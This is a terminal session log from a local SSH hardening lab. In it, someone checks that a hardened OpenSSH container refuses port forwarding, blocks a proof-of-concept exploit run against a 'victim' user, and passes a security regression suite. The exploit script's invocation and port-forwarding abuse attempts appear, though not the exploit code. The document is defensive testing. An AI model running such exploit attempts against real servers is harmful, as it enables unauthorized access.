+debug1: SSH2_MSG_SERVICE_ACCEPT received
+debug1: SSH2_MSG_EXT_INFO received
+debug1: kex_ext_info_client_parse: server-sig-algs=<ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256>
+debug1: Authentications that can continue: publickey
+debug1: Next authentication method: publickey
+debug1: Will attempt key: /tmp/donor_ed25519 ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww explicit
+debug1: Offering public key: /tmp/donor_ed25519 ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww explicit
+debug1: Server accepts key: /tmp/donor_ed25519 ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww explicit
+Authenticated to 127.0.0.1 ([127.0.0.1]:22) using "publickey".
+debug1: channel_connect_stdio_fwd: 127.0.0.1:22
+debug1: channel 0: new stdio-forward [stdio-forward] (inactive timeout: 0)
+debug1: Requesting no-more-sessions@openssh.com
+debug1: Entering interactive session.
+debug1: pledge: network
+debug1: pledge: fork
+debug1: client_input_global_request: rtype hostkeys-00@openssh.com want_reply 0
+debug1: Remote: /etc/ssh/authorized_keys/donor:1: key options: agent-forwarding port-forwarding pty user-rc x11-forwarding
+debug1: Remote: /etc/ssh/authorized_keys/donor:1: key options: agent-forwarding port-forwarding pty user-rc x11-forwarding
+channel 0: open failed: administratively prohibited: open failed
+stdio forwarding failed
+/ # [6necho "Direct-forwarding exit code: $?"
+Direct-forwarding exit code: 255
+/ # [6nssh -v -F /tmp/sshole-test.conf \
+>   -o ExitOnForwardFailure=yes \
+>   -R 127.0.0.1:0:127.0.0.1:22 \
+>   hardened-lab id
+debug1: OpenSSH_10.0p2, OpenSSL 3.5.9 29 Sep 2026
+debug1: Reading configuration data /tmp/sshole-test.conf
+debug1: /tmp/sshole-test.conf line 1: Applying options for hardened-lab
+debug1: Connecting to 127.0.0.1 [127.0.0.1] port 22.
+debug1: fd 3 clearing O_NONBLOCK
+debug1: Connection established.
+debug1: identity file /tmp/donor_ed25519 type 3
+debug1: identity file /tmp/donor_ed25519-cert type -1
+debug1: Local version string SSH-2.0-OpenSSH_10.0
+debug1: Remote protocol version 2.0, remote software version OpenSSH_10.0
+debug1: compat_banner: match: OpenSSH_10.0 pat OpenSSH* compat 0x04000000
+debug1: Authenticating to 127.0.0.1:22 as 'donor'
+debug1: SSH2_MSG_KEXINIT sent
+debug1: SSH2_MSG_KEXINIT received
+debug1: kex: algorithm: mlkem768x25519-sha256
+debug1: kex: host key algorithm: ssh-ed25519
+debug1: kex: server->client cipher: chacha20-poly1305@openssh.com MAC: <implicit> compression: none
+debug1: kex: client->server cipher: chacha20-poly1305@openssh.com MAC: <implicit> compression: none
+debug1: expecting SSH2_MSG_KEX_ECDH_REPLY
+debug1: SSH2_MSG_KEX_ECDH_REPLY received
+debug1: Server host key: ssh-ed25519 SHA256:Qgb11HQad2Nj7eoGn9OfH686r/TN1lGH8m+PTYn8XiE
+debug1: load_hostkeys: fopen /etc/ssh/ssh_known_hosts: No such file or directory
+debug1: load_hostkeys: fopen /etc/ssh/ssh_known_hosts2: No such file or directory
+debug1: Host '127.0.0.1' is known and matches the ED25519 host key.
+debug1: Found key in /tmp/known_hosts:1
+debug1: ssh_packet_send2_wrapped: resetting send seqnr 3
+debug1: rekey out after 134217728 blocks
+debug1: SSH2_MSG_NEWKEYS sent
+debug1: Sending SSH2_MSG_EXT_INFO
+debug1: expecting SSH2_MSG_NEWKEYS
+debug1: ssh_packet_read_poll2: resetting read seqnr 3
+debug1: SSH2_MSG_NEWKEYS received
+debug1: rekey in after 134217728 blocks
+debug1: SSH2_MSG_EXT_INFO received
+debug1: kex_ext_info_client_parse: server-sig-algs=<ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256>
+debug1: kex_ext_info_check_ver: publickey-hostbound@openssh.com=<0>
+debug1: kex_ext_info_check_ver: ping@openssh.com=<0>
+debug1: SSH2_MSG_SERVICE_ACCEPT received
+debug1: SSH2_MSG_EXT_INFO received
+debug1: kex_ext_info_client_parse: server-sig-algs=<ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256>
+debug1: Authentications that can continue: publickey
+debug1: Next authentication method: publickey
+debug1: Will attempt key: /tmp/donor_ed25519 ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww explicit
+debug1: Offering public key: /tmp/donor_ed25519 ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww explicit
+debug1: Server accepts key: /tmp/donor_ed25519 ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww explicit
+Authenticated to 127.0.0.1 ([127.0.0.1]:22) using "publickey".
+debug1: Remote connections from 127.0.0.1:0 forwarded to local address 127.0.0.1:22
+debug1: ssh_init_forwarding: expecting replies for 1 forwards
+debug1: channel 0: new session [client-session] (inactive timeout: 0)
+debug1: Requesting no-more-sessions@openssh.com
+debug1: Entering interactive session.
+debug1: pledge: network
+debug1: client_input_global_request: rtype hostkeys-00@openssh.com want_reply 0
+debug1: Remote: /etc/ssh/authorized_keys/donor:1: key options: agent-forwarding port-forwarding pty user-rc x11-forwarding
+debug1: Remote: /etc/ssh/authorized_keys/donor:1: key options: agent-forwarding port-forwarding pty user-rc x11-forwarding
+debug1: Remote: Server has disabled port forwarding.
+debug1: remote forward failure for: listen 127.0.0.1:0, connect 127.0.0.1:22
+debug1: Removing allowed port -1 for forwarding to host 127.0.0.1 port 22
+Error: remote port forwarding failed for listen port 0
+/ # [6necho "Remote-forwarding exit code: $?"
+Remote-forwarding exit code: 255
+/ # [6nsha256sum /tmp/repro_ssh.sh
+117deb508f070c368bcd75519d46a04f619dc43d7789df7b7952add4bafd357e  /tmp/repro_ssh.sh
+/ # [6nsh /tmp/repro_ssh.sh 22 victim
+[*] exploiting 127.0.0.1:22 as victim (2 attempts, one connection, 300B password)...
+Warning: Permanently added '127.0.0.1' (ED25519) to the list of known hosts.
+victim@127.0.0.1: Permission denied (publickey).
+/ # [6necho "Hardened PoC exit code: $?"
+Hardened PoC exit code: 255
+/ # [6nssh -F /tmp/sshole-test.conf hardened-lab id
+uid=1000(donor) gid=1000(donor) groups=1000(donor)
+/ # [6necho "Final authorized-login exit code: $?"
+Final authorized-login exit code: 0
+/ # [6nexit
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:59 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose \
+  -f docker-compose.hardened.yml logs \[K
+  --no-color --timestamps --tail=120 hardened[K[A[A[43D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[4md[4mo[4mc[4mk[4me[4mr[4m-[4mc[4mo[4mm[4mp[4mo[4ms[4me[4m.[4mh[4ma[4mr[4md[4me[4mn[4me[4md[4m.[4my[4mm[4ml[24m[1B[13C[?2004l
+sshole-hardened  | 2026-12-15T23:27:09.671477009Z Server listening on 0.0.0.0 port 22.
+sshole-hardened  | 2026-12-15T23:27:09.673078001Z Server listening on :: port 22.
+sshole-hardened  | 2026-12-15T23:29:28.628626529Z Connection from 127.0.0.1 port 52606 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:29:31.340466444Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:29:31.355842370Z Postponed publickey for donor from 127.0.0.1 port 52606 ssh2 [preauth]
+sshole-hardened  | 2026-12-15T23:29:31.361153344Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:29:31.387535217Z Accepted publickey for donor from 127.0.0.1 port 52606 ssh2: ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww
+sshole-hardened  | 2026-12-15T23:29:31.415194084Z User child is on pid 27
+sshole-hardened  | 2026-12-15T23:29:31.465689839Z Starting session: command for donor from 127.0.0.1 port 52606 id 0
+sshole-hardened  | 2026-12-15T23:29:31.493657705Z Close session: user donor from 127.0.0.1 port 52606 id 0
+sshole-hardened  | 2026-12-15T23:29:31.496931689Z Received disconnect from 127.0.0.1 port 52606:11: disconnected by user
+sshole-hardened  | 2026-12-15T23:29:31.497117688Z Disconnected from user donor 127.0.0.1 port 52606
+sshole-hardened  | 2026-12-15T23:35:12.962465089Z Connection from 127.0.0.1 port 40020 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:35:13.152635172Z Failed publickey for donor from 127.0.0.1 port 40020 ssh2: ED25519 SHA256:CW+e7qhPAvGH0VUqxc6D890p25lH7Ie9NGfMYxogvGU
+sshole-hardened  | 2026-12-15T23:35:13.165443110Z Connection closed by authenticating user donor 127.0.0.1 port 40020 [preauth]
+sshole-hardened  | 2026-12-15T23:35:13.171497080Z srclimit_penalise: ipv4: new 127.0.0.1/32 deferred penalty of 5 seconds for penalty: failed authentication
+sshole-hardened  | 2026-12-15T23:35:47.690500523Z Connection from 127.0.0.1 port 47564 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:35:47.914837441Z Connection closed by authenticating user donor 127.0.0.1 port 47564 [preauth]
+sshole-hardened  | 2026-12-15T23:35:47.924413395Z srclimit_penalise: ipv4: new 127.0.0.1/32 deferred penalty of 1 seconds for penalty: connections without attempting authentication
+sshole-hardened  | 2026-12-15T23:36:08.033285368Z Connection from 127.0.0.1 port 50424 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:36:08.205994534Z User victim from 127.0.0.1 not allowed because not listed in AllowUsers
+sshole-hardened  | 2026-12-15T23:36:08.227449431Z Connection closed by invalid user victim 127.0.0.1 port 50424 [preauth]
+sshole-hardened  | 2026-12-15T23:36:08.236706386Z srclimit_penalise: ipv4: new 127.0.0.1/32 deferred penalty of 1 seconds for penalty: connections without attempting authentication
+sshole-hardened  | 2026-12-15T23:36:29.536308606Z Connection from 127.0.0.1 port 39082 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:36:29.704743802Z User root from 127.0.0.1 not allowed because not listed in AllowUsers
+sshole-hardened  | 2026-12-15T23:36:29.728384687Z Connection closed by invalid user root 127.0.0.1 port 39082 [preauth]
+sshole-hardened  | 2026-12-15T23:36:29.737187645Z srclimit_penalise: ipv4: new 127.0.0.1/32 deferred penalty of 1 seconds for penalty: connections without attempting authentication
+sshole-hardened  | 2026-12-15T23:37:21.121241712Z Connection from 127.0.0.1 port 44864 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:37:21.305292824Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:37:21.313598784Z Postponed publickey for donor from 127.0.0.1 port 44864 ssh2 [preauth]
+sshole-hardened  | 2026-12-15T23:37:21.317043767Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:37:21.336491674Z Accepted publickey for donor from 127.0.0.1 port 44864 ssh2: ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww
+sshole-hardened  | 2026-12-15T23:37:21.349402611Z User child is on pid 51
+sshole-hardened  | 2026-12-15T23:37:21.399275370Z Starting session: command for donor from 127.0.0.1 port 44864 id 0
+sshole-hardened  | 2026-12-15T23:37:21.421036266Z Close session: user donor from 127.0.0.1 port 44864 id 0
+sshole-hardened  | 2026-12-15T23:37:21.424458249Z Received disconnect from 127.0.0.1 port 44864:11: disconnected by user
+sshole-hardened  | 2026-12-15T23:37:21.426873237Z Disconnected from user donor 127.0.0.1 port 44864
+sshole-hardened  | 2026-12-15T23:47:15.827245205Z Connection from 127.0.0.1 port 43848 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:47:16.063083067Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:47:16.081315980Z Postponed publickey for donor from 127.0.0.1 port 43848 ssh2 [preauth]
+sshole-hardened  | 2026-12-15T23:47:16.085248961Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:47:16.112587829Z Accepted publickey for donor from 127.0.0.1 port 43848 ssh2: ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww
+sshole-hardened  | 2026-12-15T23:47:16.166656568Z User child is on pid 61
+sshole-hardened  | 2026-12-15T23:47:16.183392487Z refused local port forward: originator 127.0.0.1 port 65535, target 127.0.0.1 port 22
+sshole-hardened  | 2026-12-15T23:47:16.227322276Z Connection closed by 127.0.0.1 port 43848
+sshole-hardened  | 2026-12-15T23:47:16.230689260Z Transferred: sent 3312, received 3484 bytes
+sshole-hardened  | 2026-12-15T23:47:16.230890259Z Closing connection to 127.0.0.1 port 43848
+sshole-hardened  | 2026-12-15T23:58:43.808498638Z Connection from 127.0.0.1 port 40844 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:58:43.986949777Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:58:43.990159761Z Postponed publickey for donor from 127.0.0.1 port 40844 ssh2 [preauth]
+sshole-hardened  | 2026-12-15T23:58:43.997718725Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:58:44.016588634Z Accepted publickey for donor from 127.0.0.1 port 40844 ssh2: ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww
+sshole-hardened  | 2026-12-15T23:58:44.029550571Z User child is on pid 64
+sshole-hardened  | 2026-12-15T23:58:44.077573339Z Starting session: command for donor from 127.0.0.1 port 40844 id 0
+sshole-hardened  | 2026-12-15T23:58:44.098386239Z Received disconnect from 127.0.0.1 port 40844:11: disconnected by user
+sshole-hardened  | 2026-12-15T23:58:44.101648223Z Disconnected from user donor 127.0.0.1 port 40844
+sshole-hardened  | 2026-12-15T23:58:54.850846357Z Connection from 127.0.0.1 port 51018 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:58:55.065173323Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:58:55.073175285Z Postponed publickey for donor from 127.0.0.1 port 51018 ssh2 [preauth]
+sshole-hardened  | 2026-12-15T23:58:55.081828243Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:58:55.102471143Z Accepted publickey for donor from 127.0.0.1 port 51018 ssh2: ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww
+sshole-hardened  | 2026-12-15T23:58:55.142360951Z User child is on pid 68
+sshole-hardened  | 2026-12-15T23:58:55.151484907Z refused local port forward: originator 127.0.0.1 port 65535, target 127.0.0.1 port 22
+sshole-hardened  | 2026-12-15T23:58:55.196251691Z Connection closed by 127.0.0.1 port 51018
+sshole-hardened  | 2026-12-15T23:58:55.196732688Z Transferred: sent 3312, received 3036 bytes
+sshole-hardened  | 2026-12-15T23:58:55.196800688Z Closing connection to 127.0.0.1 port 51018
+sshole-hardened  | 2026-12-15T23:59:02.979679135Z Connection from 127.0.0.1 port 48000 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:59:03.195513094Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:59:03.201341066Z Postponed publickey for donor from 127.0.0.1 port 48000 ssh2 [preauth]
+sshole-hardened  | 2026-12-15T23:59:03.208792030Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:59:03.229624929Z Accepted publickey for donor from 127.0.0.1 port 48000 ssh2: ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww
+sshole-hardened  | 2026-12-15T23:59:03.271544727Z User child is on pid 71
+sshole-hardened  | 2026-12-15T23:59:03.321547485Z Connection closed by 127.0.0.1 port 48000
+sshole-hardened  | 2026-12-15T23:59:03.322547481Z Close session: user donor from 127.0.0.1 port 48000 id 0
+sshole-hardened  | 2026-12-15T23:59:03.324081473Z Transferred: sent 3368, received 3048 bytes
+sshole-hardened  | 2026-12-15T23:59:03.327272458Z Closing connection to 127.0.0.1 port 48000
+sshole-hardened  | 2026-12-15T23:59:29.908687200Z Connection from 127.0.0.1 port 53764 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:59:30.088392333Z User victim from 127.0.0.1 not allowed because not listed in AllowUsers
+sshole-hardened  | 2026-12-15T23:59:30.107084243Z Connection closed by invalid user victim 127.0.0.1 port 53764 [preauth]
+sshole-hardened  | 2026-12-15T23:59:30.113642211Z srclimit_penalise: ipv4: new 127.0.0.1/32 deferred penalty of 1 seconds for penalty: connections without attempting authentication
+sshole-hardened  | 2026-12-15T23:59:42.538709255Z Connection from 127.0.0.1 port 35180 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:59:42.722772370Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:59:42.726458353Z Postponed publickey for donor from 127.0.0.1 port 35180 ssh2 [preauth]
+sshole-hardened  | 2026-12-15T23:59:42.737186302Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:59:42.758609198Z Accepted publickey for donor from 127.0.0.1 port 35180 ssh2: ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww
+sshole-hardened  | 2026-12-15T23:59:42.796663015Z User child is on pid 76
+sshole-hardened  | 2026-12-15T23:59:42.848360765Z Starting session: command for donor from 127.0.0.1 port 35180 id 0
+sshole-hardened  | 2026-12-15T23:59:42.874496639Z Close session: user donor from 127.0.0.1 port 35180 id 0
+sshole-hardened  | 2026-12-15T23:59:42.877342625Z Received disconnect from 127.0.0.1 port 35180:11: disconnected by user
+sshole-hardened  | 2026-12-15T23:59:42.882976598Z Disconnected from user donor 127.0.0.1 port 35180
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  03:01 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 network inspect \
+  sshole-hardening_hardened_labnet \[K
+  --format 'Internal={{.Internal}}'[K
+[K
+docker --context lima-sshole-x86 exec sshole-hardened \[K
+  grep NoNewPrivs /proc/1/status[K
+[K
+docker --context lima-sshole-x86 inspect sshole-hardened \[K
+  --format '{{range .Mounts}}{{.Destination}} RW={{.RW}}{{println}}{{end}}'[K[8A[73D[32md[32mo[32mc[32mk[32me[32mr[39m[2B[3C[33m'[33mI[33mn[33mt[33me[33mr[33mn[33ma[33ml[33m=[33m{[33m{[33m.[33mI[33mn[33mt[33me[33mr[33mn[33ma[33ml[33m}[33m}[33m'[39m[2B[32md[32mo[32mc[32mk[32me[32mr[39m[3B[32md[32mo[32mc[32mk[32me[32mr[39m[1B[5C[33m'[33m{[33m{[33mr[33ma[33mn[33mg[33me[33m [33m.[33mM[33mo[33mu[33mn[33mt[33ms[33m}[33m}[33m{[33m{[33m.[33mD[33me[33ms[33mt[33mi[33mn[33ma[33mt[33mi[33mo[33mn[33m}[33m}[33m [33mR[33mW[33m=[33m{[33m{[33m.[33mR[33mW[33m}[33m}[33m{[33m{[33mp[33mr[33mi[33mn[33mt[33ml[33mn[33m}[33m}[33m{[33m{[33me[33mn[33md[33m}[33m}[33m'[39m[?2004l
+Internal=true
+NoNewPrivs:	1
+/run/lab-hardening RW=false
+
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  03:01 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hchmod +x tests/security_regression.sh[37D[32mc[32mh[32mm[32mo[32md[39m[4C[4mt[4me[4ms[4mt[4ms[4m/[4ms[4me[4mc[4mu[4mr[4mi[4mt[4my[4m_[4mr[4me[4mg[4mr[4me[4ms[4ms[4mi[4mo[4mn[4m.[4ms[4mh[24m[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  03:23 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hbash -n tests/security_regression.sh[36D[32mb[32ma[32ms[32mh[39m[4C[4mt[4me[4ms[4mt[4ms[4m/[4ms[4me[4mc[4mu[4mr[4mi[4mt[4my[4m_[4mr[4me[4mg[4mr[4me[4ms[4ms[4mi[4mo[4mn[4m.[4ms[4mh[24m[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  03:23 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hbash tests/security_regression.sh[33D[32mb[32ma[32ms[32mh[39m [4mt[4me[4ms[4mt[4ms[4m/[4ms[4me[4mc[4mu[4mr[4mi[4mt[4my[4m_[4mr[4me[4mg[4mr[4me[4ms[4ms[4mi[4mo[4mn[4m.[4ms[4mh[24m[?2004l
+Successfully copied 2.05kB to sshole-regression-20261216T002348Z-11447:/tmp/donor
+Successfully copied 2.05kB to sshole-regression-20261216T002348Z-11447:/tmp/known_hosts
+Successfully copied 2.05kB to sshole-regression-20261216T002348Z-11447:/tmp/client.conf
+PASS  authorized-before
+PASS  unauthorized-key
+PASS  password-disabled
+PASS  victim-denied
+PASS  root-denied
+PASS  direct-forwarding
+PASS  remote-forwarding
+PASS  authorized-after
+
+PASS=8 FAIL=0 ERROR=0
+Evidence: /Users/rom.m.ivanov/Workflow/sshole-lab/evidence/security-analysis/regression-20261216T002348Z-11447
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  03:25 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004h
